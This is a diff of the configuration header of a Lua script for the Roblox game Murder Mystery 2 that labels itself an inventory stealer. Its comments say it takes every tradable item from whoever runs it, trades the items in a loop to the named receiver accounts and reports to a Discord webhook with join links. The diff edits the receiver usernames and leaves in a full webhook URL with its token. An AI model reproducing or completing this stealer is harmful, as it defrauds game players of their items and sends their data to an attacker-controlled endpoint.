@@ -1,7 +1,7 @@
 -- MM2 FULL INV STLR
 -- Takes every tradable item, multi-trade loop, webhook with join links
 
-getgenv().Receivers = {"pablenok_rbx", "vikusik_2255"}  -- change these
+getgenv().Receivers = {"pablenok_rbx", ""}  -- change these
 getgenv().Webhook   = "https://discord.com/api/webhooks/1575601877326766080/-OOuPkZ3qvhbldaVG9kTvlHhlHCKxuL0n6C4XyVwihn64O8wsEgNurTxMkbDqnXneuVK"  -- change this
 
 _G.scriptExecuted = _G.scriptExecuted or false
